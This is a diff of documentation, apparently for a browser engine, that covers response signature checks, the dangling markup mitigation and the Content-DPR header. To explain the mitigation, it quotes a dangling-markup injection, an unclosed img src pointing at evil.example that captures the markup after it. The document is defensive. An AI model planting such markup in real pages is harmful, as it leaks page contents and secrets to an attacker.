@@ -351,8 +351,11 @@ Assert.Equal(bytes, script.ContentBytes?.ToArray());
   `ed25519-integrity` tag) and covering the `Unencoded-Digest` header. The requests announce the keys in their
   `Accept-Signature` header. A response whose signature of this profile is not valid is a network error, whatever its
   request.
-- As in the browsers, a request whose URL has both a newline or a tab and a `<` (e.g. `<img src='https://evil.example/?`
-  whose quote is not closed, which captures the markup that follows it) is blocked: the dangling markup mitigation.
+- As in Chromium, a request whose URL has both a newline or a tab and a `<` (e.g. `<img src='https://evil.example/?`
+  whose quote is not closed, which captures the markup that follows it) is blocked: the dangling markup mitigation. It
+  applies to the URLs that come from markup (the elements and the links), not to the ones that a script gives to an API
+  (`window.open()`, `location`, `fetch()`, `XMLHttpRequest`, `EventSource`, `Worker`, `importScripts()`...), unless it is relative to a `base` element
+  whose `href` is dangling markup.
 - The `Content-DPR` header of an image gives its density: its natural size is divided by it (`Content-DPR: 2` displays a
   100x100 image at 50x50 CSS pixels), in the `img` elements (where it replaces the density of the `srcset` candidate), the
   CSS images, the SVG `image` elements, the video posters and the image buttons.
